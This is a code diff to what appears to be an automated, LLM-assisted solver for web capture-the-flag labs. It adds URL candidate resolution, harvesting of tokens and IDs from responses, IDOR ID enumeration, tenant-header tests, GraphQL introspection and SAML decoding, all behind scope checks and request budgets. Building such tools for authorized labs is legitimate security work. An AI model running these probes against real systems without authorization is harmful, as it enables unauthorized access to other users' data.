@@ -9,6 +9,7 @@ anonymous HTTP session cookie jar (`http_opener`).
 from __future__ import annotations
 
 import base64
+from collections import deque
 from concurrent.futures import ThreadPoolExecutor
 import hashlib
 import hmac
@@ -19,9 +20,12 @@ import os
 import re
 import socket
 import struct
+import time
 import urllib.error
 import urllib.parse
 import urllib.request
+import xml.etree.ElementTree as ET
+import zlib
 from typing import Any
 
 from .flag_engine import CTFFlagDetector, CTFResultValidator
@@ -36,11 +40,16 @@ MAX_OBSERVED_JSON = 32
 MAX_OBSERVED_TEXT_CHARS = 3000
 
 
+def _is_gateway_prefix(prefix: str) -> bool:
+    """Return True only for `/c/<slug>` gateway-style mount prefixes."""
+    return bool(re.fullmatch(r"/c/[A-Za-z0-9._-]+", str(prefix or "").strip()))
+
+
 def _compute_origin_and_prefix(target_url: str) -> tuple[str, str]:
     p = urllib.parse.urlparse(target_url)
     origin = f"{p.scheme}://{p.netloc}"
     path = p.path or "/"
-    m = re.match(r"^(/c/LAB-\d{1,5})(?:/|$)", path, re.I)
+    m = re.match(r"^(/c/[A-Za-z0-9._-]+)(?:/|$)", path, re.I)
     if m:
         return origin, m.group(1)
     clean = path.rstrip("/")
@@ -49,24 +58,51 @@ def _compute_origin_and_prefix(target_url: str) -> tuple[str, str]:
     return origin, ""
 
 
-def _resolve_challenge_url(rel_or_url: str, target_url: str, origin: str, base_prefix: str) -> str:
+def _resolve_candidate_urls(rel_or_url: str, target_url: str, origin: str, base_prefix: str) -> list[str]:
+    """
+    Return RFC 3986-first ordered candidate URLs, rejecting forbidden instance
+    control routes and `/labs/` references.
+
+    - Non-gateway prefixes (e.g. `/w06/`, `/titan_web/`): root-relative `/foo`
+      tries `[origin + /foo, origin + base_prefix + /foo]`.
+    - Gateway mounts (`/c/<slug>`): root-relative `/foo` tries
+      `[origin + base_prefix + /foo, origin + /foo]` (allowing 404 fallback).
+    """
     raw = str(rel_or_url or "").strip()
     if not raw or raw.startswith(("#", "javascript:", "mailto:", "data:")):
-        return ""
+        return []
     if any(f in raw for f in _FORBIDDEN_SUBPATHS):
-        return ""
+        return []
     if raw.startswith(("http://", "https://")):
-        return raw
-    if raw.startswith("/labs/") and base_prefix:
-        return ""
+        if any(f in raw for f in _FORBIDDEN_SUBPATHS):
+            return []
+        if urllib.parse.urlparse(raw).path.startswith("/labs/"):
+            return []
+        return [raw]
+    if raw.startswith("/labs/"):
+        return []
     if raw.startswith("/c/"):
-        return origin + raw
+        return [origin + raw]
     if raw.startswith("/"):
         if base_prefix and not raw.startswith(base_prefix + "/") and raw != base_prefix:
-            return origin + base_prefix + raw
-        return origin + raw
+            prefixed = origin + base_prefix + raw
+            rooted = origin + raw
+            if _is_gateway_prefix(base_prefix):
+                return list(dict.fromkeys([prefixed, rooted]))
+            return list(dict.fromkeys([rooted, prefixed]))
+        return [origin + raw]
     base_dir = target_url if target_url.endswith("/") else target_url + "/"
-    return urllib.parse.urljoin(base_dir, raw)
+    joined = urllib.parse.urljoin(base_dir, raw)
+    if any(f in joined for f in _FORBIDDEN_SUBPATHS):
+        return []
+    if urllib.parse.urlparse(joined).path.startswith("/labs/"):
+        return []
+    return [joined]
+
+
+def _resolve_challenge_url(rel_or_url: str, target_url: str, origin: str, base_prefix: str) -> str:
+    cands = _resolve_candidate_urls(rel_or_url, target_url, origin, base_prefix)
+    return cands[0] if cands else ""
 
 
 def _strip_tags(raw_html: str) -> str:
@@ -74,6 +110,111 @@ def _strip_tags(raw_html: str) -> str:
     txt = re.sub(r"<[^>]+>", " ", txt)
     txt = html.unescape(txt)
     return re.sub(r"\s+", " ", txt).strip()
+
+
+def strip_html_boilerplate(raw_html: str) -> str:
+    """Strip <script> and <style> blocks and collapse whitespace while keeping markup/comments."""
+    cleaned = re.sub(r"<script\b[\s\S]*?</script>", " ", str(raw_html or ""), flags=re.I)
+    cleaned = re.sub(r"<style\b[\s\S]*?</style>", " ", cleaned, flags=re.I)
+    return re.sub(r"\s+", " ", cleaned).strip()
+
+
+def _clean_observation_snippet(body_txt: str, is_json: bool, limit: int = 900) -> str:
+    """Preserve meaningful HTML content (e.g. <main> errors) by stripping boilerplate before truncation."""
+    raw = str(body_txt or "")
+    lim = max(0, int(limit))
+    if is_json:
+        return raw[:lim]
+    head_probe = raw[:1500].lower()
+    if not any(tok in head_probe for tok in ("<html", "<!doctype", "<head", "<style", "<main")):
+        return raw[:lim]
+    excerpt = raw
+    if "<main" in raw.lower():
+        m_main = re.search(r"<main\b[\s\S]*?</main>", raw, re.I)
+        if m_main:
+            excerpt = m_main.group(0)
+    return strip_html_boilerplate(excerpt)[:lim]
+
+
+def _select_prioritized_observations(
+    response_history: deque[dict[str, Any]] | list[dict[str, Any]],
+    llm_turn_observations: list[dict[str, Any]],
+) -> list[dict[str, Any]]:
+    """
+    Combine (a) up to 4 most informative non-404 responses from Steps 1-7 with
+    (b) all recent llm_turn_observations (last 8) so later LLM turns always see
+    earlier LLM turns' actual HTTP responses even after 30+ probes.
+    """
+    recent_llm = list(llm_turn_observations[-8:])
+    seen_keys = {
+        (
+            str(ob.get("method") or ""),
+            str(ob.get("url") or ""),
+            int(ob.get("status") or 0),
+            str(ob.get("body_snippet") or "")[:80],
+        )
+        for ob in recent_llm
+    }
+    high_status = {400, 401, 403, 405, 422, 500}
+    candidates: list[tuple[int, int, dict[str, Any]]] = []
+    for idx, ob in enumerate(response_history):
+        status = int(ob.get("status") or 0)
+        if status in (0, 404):
+            continue
+        k = (
+            str(ob.get("method") or ""),
+            str(ob.get("url") or ""),
+            status,
+            str(ob.get("body_snippet") or "")[:80],
+        )
+        if k in seen_keys:
+            continue
+        is_json = bool(
+            ob.get("is_json")
+            or "json" in str(ob.get("content_type") or "").lower()
+            or str(ob.get("body_snippet") or "").lstrip().startswith(("{", "["))
+        )
+        score = (2 if status in high_status else 0) + (1 if is_json else 0)
+        candidates.append((score, idx, ob))
+    candidates.sort(key=lambda item: (-item[0], -item[1]))
+    top_prior: list[dict[str, Any]] = []
+    for _sc, _idx, ob in candidates:
+        if len(top_prior) >= 4:
+            break
+        k = (
+            str(ob.get("method") or ""),
+            str(ob.get("url") or ""),
+            int(ob.get("status") or 0),
+            str(ob.get("body_snippet") or "")[:80],
+        )
+        if k in seen_keys:
+            continue
+        seen_keys.add(k)
+        top_prior.append(ob)
+    return top_prior + recent_llm
+
+
+def _classify_execution_class(
+    *,
+    providers_used: list[str],
+    live_turns: int,
+    fallback_turns: int,
+    mock_turns: int,
+) -> str:
+    """Return one mutually exclusive LLM execution state label."""
+    has_mock = any(
+        str(p or "").strip().lower().startswith(("mock", "local_mock"))
+        for p in providers_used
+    )
+    if has_mock and mock_turns > 0:
+        return "MOCKED_MODEL"
+    if live_turns >= 1 and fallback_turns == 0:
+        return "LIVE_LLM_COMPLETED"
+    if live_turns >= 1 and fallback_turns >= 1:
+        return "QUOTA_INTERRUPTED_PARTIAL_LIVE"
+    if live_turns == 0 and fallback_turns >= 1:
+        return "OFFLINE_FALLBACK_ZERO_TOKENS"
+    return "NO_ACTION"
 
 
 def _parse_html_forms(raw_html: str, current_url: str, origin: str, base_prefix: str) -> list[dict[str, Any]]:
@@ -401,6 +542,289 @@ def _score_audit_control(
     return score
 
 
+_ENTITY_KEYS = (
+    "id", "order_id", "user_id", "account_id", "ticket_id", "doc_id", "file_id",
+    "token", "reset_token", "code", "state", "nonce", "capability", "session_id",
+    "conversation_id", "key", "secret",
+)
+
+
+def _infer_synthetic_field_value(field_name: str, error_msg: str = "", entities: dict[str, list[str]] | None = None) -> Any:
+    nm = str(field_name or "").lower()
+    err = str(error_msg or "").lower()
+    if entities:
+        for k in (nm, field_name):
+            if k in entities and entities[k]:
+                return entities[k][0]
+    if "bool" in err or any(k in nm for k in ("confirm", "agree", "accept", "enabled", "active", "verified")):
+        return True
+    if "int" in err or "integer" in err or any(k in nm for k in ("qty", "quantity", "count", "limit", "age", "amount", "cents", "price")):
+        return 100 if ("cent" in nm or "price" in nm or "amount" in nm) else 1
+    if "float" in err or "number" in err:
+        return 1.0
+    if "list" in err or "array" in err or nm.endswith("s") and nm in ("items", "tags", "ids", "coupons", "roles"):
+        return ["sample"]
+    if "dict" in err or "object" in err:
+        return {}
+    if "email" in nm or "email" in err:
+        return "student@local.test"
+    if "url" in nm or "uri" in nm or "redirect" in nm:
+        return "http://127.0.0.1/"
+    if "pin" in nm or "otp" in nm or "code" in nm:
+        return "1234"
+    if "pass" in nm:
+        return "Pass123!"
+    if "user" in nm:
+        return "student"
+    if "role" in nm:
+        return "user"
+    return "test"
+
+
+def _adapt_payload_from_validation_error(
+    status: int,
+    body: str,
+    current_payload: dict[str, Any],
+    entities: dict[str, list[str]] | None = None,
+) -> dict[str, Any] | None:
+    """Parse HTTP 400/422 JSON validation errors (e.g. Pydantic `detail[].loc`) and build a compliant retry payload."""
+    if status not in (400, 422) or not body:
+        return None
+    adapted = dict(current_payload or {})
+    changed = False
+
+    def _set_nested(loc_parts: list[str], err_msg: str) -> None:
+        nonlocal changed
+        clean_parts = [str(p) for p in loc_parts if str(p) not in ("body", "json", "payload")]
+        if not clean_parts:
+            return
+        cur = adapted
+        for part in clean_parts[:-1]:
+            if not isinstance(cur.get(part), dict):
+                cur[part] = {}
+            cur = cur[part]
+        leaf = clean_parts[-1]
+        if leaf not in cur or "type" in err_msg.lower() or "expected" in err_msg.lower() or "invalid" in err_msg.lower():
+            new_val = _infer_synthetic_field_value(leaf, err_msg, entities)
+            if cur.get(leaf) != new_val:
+                cur[leaf] = new_val
+                changed = True
+
+    if body.lstrip().startswith("{"):
+        try:
+            obj = json.loads(body)
+            details = obj.get("detail")
+            if isinstance(details, list):
+                for item in details[:12]:
+                    if isinstance(item, dict):
+                        loc = item.get("loc")
+                        msg = f"{item.get('type', '')} {item.get('msg', '')}"
+                        if isinstance(loc, list):
+                            _set_nested(loc, msg)
+            for list_key in ("missing", "required", "missing_fields", "errors"):
+                lv = obj.get(list_key)
+                if isinstance(lv, list):
+                    for entry in lv[:10]:
+                        if isinstance(entry, str) and re.fullmatch(r"[A-Za-z_][A-Za-z0-9_]{0,40}", entry):
+                            if entry not in adapted:
+                                adapted[entry] = _infer_synthetic_field_value(entry, "", entities)
+                                changed = True
+                elif isinstance(lv, dict):
+                    for dk, dv in list(lv.items())[:10]:
+                        dks = str(dk).strip()
+                        if re.fullmatch(r"[A-Za-z_][A-Za-z0-9_]{0,40}", dks) and dks not in adapted:
+                            adapted[dks] = _infer_synthetic_field_value(dks, str(dv or ""), entities)
+                            changed = True
+            err_field = obj.get("field")
+            if isinstance(err_field, str) and err_field not in adapted:
+                adapted[err_field] = _infer_synthetic_field_value(err_field, str(obj.get("error") or ""), entities)
+                changed = True
+        except Exception:
+            pass
+
+    if not changed:
+        _stop_words = {
+            "a", "an", "the", "field", "fields", "param", "parameter", "value",
+            "string", "integer", "json", "body", "missing", "required", "error",
+            "request", "payload", "object", "valid", "invalid", "expected",
+            "provided", "given", "must", "true", "false", "null", "none", "is",
+        }
+        for fm in re.finditer(
+            r"(?:missing|required|expected)\s+(?:field|param(?:eter)?|key)?\s*[:'\"]?([A-Za-z_][A-Za-z0-9_]{1,40})['\"]?",
+            body,
+            re.I,
+        ):
+            fname = fm.group(1)
+            if fname.lower() in _stop_words:
+                continue
+            if fname not in adapted:
+                adapted[fname] = _infer_synthetic_field_value(fname, body[:200], entities)
+                changed = True
+        if not changed and re.search(r"missing|required", body, re.I):
+            for qm in re.finditer(r"['\"]([A-Za-z_][A-Za-z0-9_]{1,40})['\"]", body):
+                fname = qm.group(1)
+                if fname.lower() in _stop_words:
+                    continue
+                if fname not in adapted:
+                    adapted[fname] = _infer_synthetic_field_value(fname, body[:200], entities)
+                    changed = True
+    return adapted if changed else None
+
+
+def _extract_entities_from_response(
+    body: str,
+    headers: dict[str, str],
+    store_dict: dict[str, list[str]],
+) -> None:
+    """Harvest structured entity IDs, tokens, and nonces from JSON, HTML, and headers."""
+    def _put(key: str, val: Any) -> None:
+        k = str(key).lower().strip()
+        if k not in _ENTITY_KEYS:
+            return
+        sv = str(val).strip()
+        if not sv or len(sv) > 256:
+            return
+        bucket = store_dict.setdefault(k, [])
+        if sv not in bucket and len(bucket) < 12:
+            bucket.append(sv)
+
+    def _walk_json(obj: Any, depth: int = 0) -> None:
+        if depth > 4:
+            return
+        if isinstance(obj, dict):
+            for k, v in obj.items():
+                if isinstance(v, (str, int)) and not isinstance(v, bool):
+                    _put(k, v)
+                else:
+                    _walk_json(v, depth + 1)
+        elif isinstance(obj, list):
+            for item in obj[:10]:
+                _walk_json(item, depth + 1)
+
+    if body and body.lstrip().startswith(("{", "[")):
+        try:
+            _walk_json(json.loads(body))
+        except Exception:
+            pass
+    if body:
+        for nm, vl in re.findall(r"""<input[^>]+name=["']([^"']+)["'][^>]+value=["']([^"']+)["']""", body, re.I):
+            _put(nm, html.unescape(vl))
+        for qk, qv in re.findall(r"[?&]([a-zA-Z_]{2,24})=([A-Za-z0-9._\-]{2,120})", body):
+            _put(qk, qv)
+    for hk, hv in (headers or {}).items():
+        lk = hk.lower()
+        if lk == "location":
+            qp = urllib.parse.parse_qs(urllib.parse.urlparse(hv).query)
+            for k in _ENTITY_KEYS:
+                for v in qp.get(k, []):
+                    _put(k, v)
+        elif any(t in lk for t in ("request-id", "session-id", "reset-token", "nonce", "state", "token")):
+            norm_k = lk.replace("x-", "").replace("-", "_")
+            if norm_k in _ENTITY_KEYS:
+                _put(norm_k, hv)
+            elif "token" in lk:
+                _put("token", hv)
+
+
+def _substitute_template_url(url_template: str, entities: dict[str, list[str]]) -> list[str]:
+    """Expand `{id}` / `{order_id}` URL placeholders with harvested values (bounded)."""
+    placeholders = re.findall(r"\{([A-Za-z0-9_]+)\}", url_template)
+    if not placeholders:
+        return [url_template]
+    urls: list[str] = []
+    cur_list = [url_template]
+    for ph in placeholders[:3]:
+        low = ph.lower()
+        vals = list(entities.get(low) or entities.get("id") or ["1", "2"])[:2]
+        nxt: list[str] = []
+        for u in cur_list:
+            for v in vals:
+                nxt.append(u.replace("{" + ph + "}", urllib.parse.quote(str(v), safe="")))
+        cur_list = nxt[:4]
+    urls.extend(cur_list)
+    return list(dict.fromkeys(urls))
+
+
+def _build_graphql_arg_value(arg_name: str, type_obj: dict[str, Any] | None, entities: dict[str, list[str]]) -> str:
+    """Format a safe typed scalar literal for a required GraphQL argument."""
+    def _unwrap(t: dict[str, Any] | None) -> str:
+        cur = t or {}
+        for _ in range(4):
+            if cur.get("name"):
+                return str(cur["name"])
+            cur = cur.get("ofType") or {}
+        return "String"
+
+    tname = _unwrap(type_obj)
+    low_n = arg_name.lower()
+    if tname == "Int":
+        val = (entities.get(low_n) or entities.get("id") or ["1"])[0]
+        return str(int(val)) if str(val).isdigit() else "1"
+    if tname == "Float":
+        return "1.0"
+    if tname == "Boolean":
+        return "true"
+    val = (entities.get(low_n) or entities.get("id") or ["1"])[0]
+    safe_s = str(val).replace("\\", "").replace('"', "")
+    return f'"{safe_s}"'
+
+
+def _inspect_saml_payloads(text: str) -> list[dict[str, Any]]:
+    """Safely decode Base64/zlib SAML assertions and extract XML identity claims (no DTD/XXE)."""
+    results: list[dict[str, Any]] = []
+    candidates: list[str] = []
+    for m in re.findall(r"""SAML(?:Response|Request)["']?\s*[:=]\s*["']?([A-Za-z0-9+/=_%-]{24,8192})""", text):
+        candidates.append(urllib.parse.unquote(m))
+    if "<Assertion" in text or "<saml:Assertion" in text:
+        candidates.append(text)
+
+    for raw_c in candidates[:4]:
+        xml_str = raw_c
+        if not xml_str.lstrip().startswith("<"):
+            try:
+                pad = raw_c + ("=" * ((4 - len(raw_c) % 4) % 4))
+                raw_b = base64.b64decode(pad)
+                if raw_b.lstrip().startswith(b"<"):
+                    xml_str = raw_b.decode("utf-8", errors="ignore")
+                else:
+                    for wbits in (-15, 15):
+                        try:
+                            xml_str = zlib.decompress(raw_b, wbits).decode("utf-8", errors="ignore")
+                            break
+                        except Exception:
+                            continue
+            except Exception:
+                continue
+        if "<" not in xml_str or "Assertion" not in xml_str:
+            continue
+        # Strip any DOCTYPE / ENTITY declarations before safe stdlib parsing
+        sanitized = re.sub(r"<!DOCTYPE[^>]*>", "", xml_str, flags=re.I)
+        sanitized = re.sub(r"<!ENTITY[^>]*>", "", sanitized, flags=re.I)
+        try:
+            root = ET.fromstring(sanitized)
+        except Exception:
+            results.append({"parsed": False, "raw_xml": sanitized[:2000], "claims": {}})
+            continue
+        claims: dict[str, Any] = {"attributes": {}, "has_signature": False}
+        for el in root.iter():
+            tag = el.tag.split("}")[-1]
+            if tag == "NameID" and el.text:
+                claims["name_id"] = el.text.strip()
+            elif tag == "Issuer" and el.text:
+                claims["issuer"] = el.text.strip()
+            elif tag == "Audience" and el.text:
+                claims["audience"] = el.text.strip()
+            elif tag == "Signature":
+                claims["has_signature"] = True
+            elif tag == "Attribute":
+                aname = el.attrib.get("Name") or el.attrib.get("FriendlyName") or ""
+                vals = [c.text.strip() for c in el if c.tag.split("}")[-1] == "AttributeValue" and c.text]
+                if aname and vals:
+                    claims["attributes"][aname] = vals if len(vals) > 1 else vals[0]
+        results.append({"parsed": True, "claims": claims, "raw_xml": sanitized[:3000]})
+    return results
+
+
 def investigate_web_ctf(
     *,
     spec: CTFChallengeSpec,
@@ -412,10 +836,19 @@ def investigate_web_ctf(
     flag_detector: CTFFlagDetector | None = None,
     flag_validator: CTFResultValidator | None = None,
     timeout: float = 3.5,
+    investigator_http_cap: int | None = None,
+    reasoner: Any | None = None,
 ) -> tuple[list[tuple[str, str, str]], list[str], list[str], str]:
     target_url = str(spec.target_url or "").strip()
     if not target_url:
         return [], [], [], "No target_url supplied."
+
+    max_http_global = int(spec.budget.max_http_requests)
+    effective_http_cap = (
+        min(max_http_global, max(1, int(investigator_http_cap)))
+        if investigator_http_cap is not None
+        else max_http_global
+    )
 
     origin, base_prefix = _compute_origin_and_prefix(target_url)
     blobs: list[tuple[str, str, str]] = []
@@ -433,6 +866,7 @@ def investigate_web_ctf(
     discovered_kids: list[str] = []
     discovered_secrets: list[str] = []
     discovered_hashes: list[tuple[str, str]] = []  # (user, md5/sha1/sha256)
+    harvested_entities: dict[str, list[str]] = {}
     found_valid_flag = False
     submitted_tokens: set[str] = set()
     visited_gets: dict[str, dict[str, Any]] = {}
@@ -440,6 +874,18 @@ def investigate_web_ctf(
     endpoints_found: list[tuple[str, str]] = []
     page_custom_headers: list[str] = []
     page_cwe_id = ""
+    blind_probes_used = 0
+    _start_reqs = counters["http_requests"]
+    investigate_start_ts = time.monotonic()
+    first_evidence_ts: float | None = None
+    verified_ts: float | None = None
+    landing_html = ""
+    response_history: deque[dict[str, Any]] = deque(maxlen=40)
+    seen_resp_fps: set[tuple[int, str]] = set()
+    adapted_schema_endpoints: set[tuple[str, str]] = set()
+
+    def _has_budget(margin: int = 0) -> bool:
+        return counters["http_requests"] + margin < effective_http_cap
 
     def _harvest_secrets_from_text(txt: str) -> None:
         for jm in re.findall(r"eyJ[A-Za-z0-9_-]{8,}\.eyJ[A-Za-z0-9_-]{8,}\.[A-Za-z0-9_-]*", txt):
@@ -489,7 +935,7 @@ def investigate_web_ctf(
             observed_texts.append(txt[:MAX_OBSERVED_TEXT_CHARS])
 
     def _check_early_win(src: str, meth: str, txt: str) -> None:
-        nonlocal found_valid_flag
+        nonlocal found_valid_flag, first_evidence_ts, verified_ts
         if not txt or found_valid_flag:
             return
         _append_bounded_blob(src, meth, txt)
@@ -507,6 +953,10 @@ def investigate_web_ctf(
             vr = flag_validator.validate_candidate(c, spec, http_opener=http_opener)
             if vr.get("validation_status") == "VALID":
                 found_valid_flag = True
+                now_ts = time.monotonic()
+                verified_ts = now_ts
+                if first_evidence_ts is None:
+                    first_evidence_ts = now_ts
                 return
 
     def _do_req(
@@ -518,6 +968,7 @@ def investigate_web_ctf(
         label: str = "web_probe",
         check_stage2: bool = True,
     ) -> dict[str, Any]:
+        nonlocal first_evidence_ts
         if found_valid_flag:
             return {"ok": False, "status": 0, "headers": {}, "body": "", "early_stop": True}
         ok_sc, why_sc = spec.scope.is_url_authorized(url)
@@ -525,7 +976,7 @@ def investigate_web_ctf(
             return {"ok": False, "blocked": True, "reason": why_sc, "status": 0, "headers": {}, "body": ""}
         if any(f in url for f in _FORBIDDEN_SUBPATHS):
             return {"ok": False, "blocked": True, "reason": "forbidden_instance_control", "status": 0, "headers": {}, "body": ""}
-        if counters["http_requests"] >= int(spec.budget.max_http_requests):
+        if counters["http_requests"] >= effective_http_cap:
             return {"ok": False, "blocked": True, "reason": "http_budget_exceeded", "status": 0, "headers": {}, "body": ""}
         counters["http_requests"] += 1
 
@@ -564,6 +1015,39 @@ def investigate_web_ctf(
         if resp_info["cookies"]:
             observed_cookies.extend(resp_info["cookies"])
         body_txt = resp_info["body"]
+        status_int = int(resp_info.get("status") or 0)
+        is_json_body = bool(body_txt.lstrip().startswith(("{", "[")))
+        resp_fp = (status_int, hashlib.sha256(body_txt.encode("utf-8", errors="ignore")).hexdigest()[:12])
+        is_novel_fp = resp_fp not in seen_resp_fps
+        seen_resp_fps.add(resp_fp)
+        resp_info["resp_fp"] = resp_fp
+        resp_info["novel_fp"] = is_novel_fp
+        obs_entry = {
+            "method": method.upper(),
+            "url": url,
+            "status": status_int,
+            "content_type": str(resp_info["headers"].get("content-type") or "")[:80],
+            "body_snippet": _clean_observation_snippet(body_txt, is_json_body, limit=900),
+            "headers_hint": "; ".join(
+                f"{k}={v[:60]}"
+                for k, v in list(resp_info["headers"].items())[:8]
+                if k in ("location", "www-authenticate", "x-error", "set-cookie", "allow")
+            ),
+            "is_json": is_json_body,
+        }
+        response_history.append(obs_entry)
+        resp_info["obs_entry"] = obs_entry
+        if first_evidence_ts is None and status_int in (200, 400, 401, 403, 405, 422, 500) and body_txt.strip():
+            low_body = body_txt[:1000].lower()
+            if (
+                is_json_body
+                or label.startswith("llm_diag_")
+                or "<form" in low_body
+                or "missing" in low_body
+                or "required" in low_body
+                or status_int in (400, 401, 403, 405, 422, 500)
+            ):
+                first_evidence_ts = time.monotonic()
         hdr_blob = "\n".join(f"{k}: {v}" for k, v in resp_info["headers"].items())
         if body_txt.lstrip().startswith("{") and len(observed_json) < MAX_OBSERVED_JSON:
             try:
@@ -573,6 +1057,12 @@ def investigate_web_ctf(
             except Exception:
                 pass
 
+        _extract_entities_from_response(body_txt, resp_info["headers"], harvested_entities)
+        if body_txt and ("SAML" in body_txt or "<Assertion" in body_txt or "<saml:Assertion" in body_txt):
+            for saml_rec in _inspect_saml_payloads(body_txt):
+                _append_bounded_blob(f"{method} {url} [SAML]", "web_saml_decode", json.dumps(saml_rec["claims"]))
+                if saml_rec.get("raw_xml"):
+                    _append_bounded_blob(f"{method} {url} [SAML_XML]", "web_saml_xml", saml_rec["raw_xml"])
         _check_early_win(f"{method} {url}", label, f"{hdr_blob}\n{body_txt}")
 
         if check_stage2 and not found_valid_flag and body_txt:
@@ -596,18 +1086,40 @@ def investigate_web_ctf(
                         _do_req("POST", a_url, body=json.dumps({"trace": tr, "cwe_id": page_cwe_id}), headers={"Content-Type": "application/json"}, label="stage2_arch_json", check_stage2=False)
         return resp_info
 
+    def _do_get_candidates(rel_or_url: str, *, label: str = "web_candidate_get", headers: dict[str, str] | None = None) -> dict[str, Any]:
+        """Try ordered RFC 3986-first candidate URLs, falling back on HTTP 404 only when authorized."""
+        cands = _resolve_candidate_urls(rel_or_url, target_url, origin, base_prefix)
+        last: dict[str, Any] = {"ok": False, "status": 0, "headers": {}, "body": ""}
+        for idx, cand_url in enumerate(cands):
+            if idx > 0:
+                ok_alt, _ = spec.scope.is_url_authorized(cand_url)
+                if not ok_alt:
+                    continue
+            if cand_url in visited_gets:
+                last = visited_gets[cand_url]
+                if last.get("status") != 404:
+                    return last
+                continue
+            r = _do_req("GET", cand_url, headers=headers, label=label if idx == 0 else f"{label}_fallback")
+            visited_gets[cand_url] = r
+            last = r
+            if r.get("status") != 404:
+                return r
+        return last
+
     # --- STEP 1: Root page & public lab briefing metadata ---
     root_resp = _do_req("GET", target_url, label="web_root_response")
     if not root_resp.get("ok"):
         return blobs, used_tools, ev_ids, f"Target unreachable or blocked ({root_resp.get('reason') or root_resp.get('error')})."
 
     root_body = root_resp["body"]
+    landing_html = root_body
     _append_observed_text(_strip_tags(root_body))
     ev0 = store.store_evidence(spec.challenge_id, "web_interactive_root", target_url, root_body[:3000])
     ev_ids.append(ev0["evidence_id"])
 
     lab_m = re.search(r"\b(LAB-\d{3,4})\b", target_url + " " + spec.title, re.I)
-    if lab_m and counters["http_requests"] < int(spec.budget.max_http_requests) - 4:
+    if lab_m and counters["http_requests"] < effective_http_cap - 4:
         brief_url = f"{origin}/labs/{lab_m.group(1).upper()}"
         br = _do_req("GET", brief_url, label="web_lab_briefing", check_stage2=False)
         if br.get("ok") and br.get("status") == 200:
@@ -650,33 +1162,45 @@ def investigate_web_ctf(
                 secondary_preview_urls.append(ep_url)
 
         if meth == "GET" and ep_url not in visited_gets:
-            gr = _do_req("GET", ep_url, label="web_declared_get")
-            visited_gets[ep_url] = gr
-            if gr.get("ok") and gr.get("body"):
-                _append_observed_text(_strip_tags(gr["body"]))
-                for fm in _parse_html_forms(gr["body"], ep_url, origin, base_prefix):
-                    if not any(f["action"] == fm["action"] and f["method"] == fm["method"] for f in forms_found):
-                        forms_found.append(fm)
-                # Sequential tenant/header drift test if custom X-* header documented
-                for ch in page_custom_headers[:1]:
-                    _do_req("GET", ep_url, headers={ch: "acme"}, label="web_custom_hdr_a")
-                    _do_req("GET", ep_url, headers={ch: "tenant_b"}, label="web_custom_hdr_b")
-                # IDOR numeric/TCK ID enumeration
-                idm = re.search(r"/((?:TCK-)?\d{1,5})(?:$|\?)", ep_url)
-                if idm and not found_valid_flag:
-                    raw_id = idm.group(1)
-                    if raw_id.startswith("TCK-"):
-                        num = int(raw_id.split("-", 1)[1])
-                        alts = [f"TCK-{num + 1}", f"TCK-{max(1, num - 1)}", "TCK-1000", "TCK-1002"]
-                    else:
-                        num = int(raw_id)
-                        alts = [str(num + 1), str(num + 2), str(max(0, num - 1)), "1", "2", "0"]
-                    prefix_u = ep_url[: ep_url.rfind(raw_id)]
-                    suffix_u = ep_url[ep_url.rfind(raw_id) + len(raw_id) :]
-                    for alt_id in alts[:4]:
-                        au = prefix_u + alt_id + suffix_u
-                        if au not in visited_gets and not found_valid_flag:
-                            visited_gets[au] = _do_req("GET", au, label="web_idor_enum")
+            # Expand templated URLs like /items/{id} using harvested entities first
+            target_get_urls = _substitute_template_url(ep_url, harvested_entities) if "{" in ep_url and "}" in ep_url else [ep_url]
+            for tgt_u in target_get_urls[:3]:
+                if found_valid_flag or not _has_budget():
+                    break
+                if tgt_u in visited_gets:
+                    continue
+                ep_parsed = urllib.parse.urlparse(tgt_u)
+                ep_path = ep_parsed.path
+                rel_for_fb = ep_path[len(base_prefix):] if (base_prefix and ep_path.startswith(base_prefix + "/")) else ep_path
+                if ep_parsed.query:
+                    rel_for_fb = f"{rel_for_fb}?{ep_parsed.query}"
+                gr = _do_get_candidates(rel_for_fb, label="web_declared_get") if rel_for_fb.startswith("/") and tgt_u.startswith(origin) else _do_req("GET", tgt_u, label="web_declared_get")
+                visited_gets[tgt_u] = gr
+                if gr.get("ok") and gr.get("body"):
+                    _append_observed_text(_strip_tags(gr["body"]))
+                    for fm in _parse_html_forms(gr["body"], tgt_u, origin, base_prefix):
+                        if not any(f["action"] == fm["action"] and f["method"] == fm["method"] for f in forms_found):
+                            forms_found.append(fm)
+                    # Sequential tenant/header drift test if custom X-* header documented
+                    for ch in page_custom_headers[:1]:
+                        _do_req("GET", tgt_u, headers={ch: "acme"}, label="web_custom_hdr_a")
+                        _do_req("GET", tgt_u, headers={ch: "tenant_b"}, label="web_custom_hdr_b")
+                    # IDOR numeric/TCK ID enumeration
+                    idm = re.search(r"/((?:TCK-)?\d{1,5})(?:$|\?)", tgt_u)
+                    if idm and not found_valid_flag:
+                        raw_id = idm.group(1)
+                        if raw_id.startswith("TCK-"):
+                            num = int(raw_id.split("-", 1)[1])
+                            alts = [f"TCK-{num + 1}", f"TCK-{max(1, num - 1)}", "TCK-1000", "TCK-1002"]
+                        else:
+                            num = int(raw_id)
+                            alts = [str(num + 1), str(num + 2), str(max(0, num - 1)), "1", "2", "0"]
+                        prefix_u = tgt_u[: tgt_u.rfind(raw_id)]
+                        suffix_u = tgt_u[tgt_u.rfind(raw_id) + len(raw_id) :]
+                        for alt_id in alts[:4]:
+                            au = prefix_u + alt_id + suffix_u
+                            if au not in visited_gets and not found_valid_flag:
+                                visited_gets[au] = _do_req("GET", au, label="web_idor_enum")
 
         if not page_cwe_id:
             cm2 = re.search(r"\b(CWE-\d{1,4})\b", "\n".join(observed_texts), re.I)
@@ -764,13 +1288,21 @@ def investigate_web_ctf(
     for gurl in graphql_urls:
         if found_valid_flag:
             break
-        intro_q = {"query": "{__schema{queryType{name} mutationType{name} types{name kind fields{name args{name}}}}}"}
+        intro_q = {
+            "query": (
+                "{__schema{queryType{name} mutationType{name} "
+                "types{name kind fields{name type{kind name ofType{kind name}} "
+                "args{name type{kind name ofType{kind name}}}}}}}"
+            )
+        }
         gr = _do_req("POST", gurl, body=json.dumps(intro_q), headers={"Content-Type": "application/json"}, label="web_graphql_introspect")
         field_names: list[str] = []
+        field_meta: dict[str, dict[str, Any]] = {}
         mut_names: list[str] = []
         if gr.get("ok") and gr.get("body"):
             try:
                 gj = json.loads(gr["body"])
+                q_type_name = (((gj.get("data") or {}).get("__schema") or {}).get("queryType") or {}).get("name") or "Query"
                 for tp in (((gj.get("data") or {}).get("__schema") or {}).get("types") or []):
                     tname = str(tp.get("name") or "")
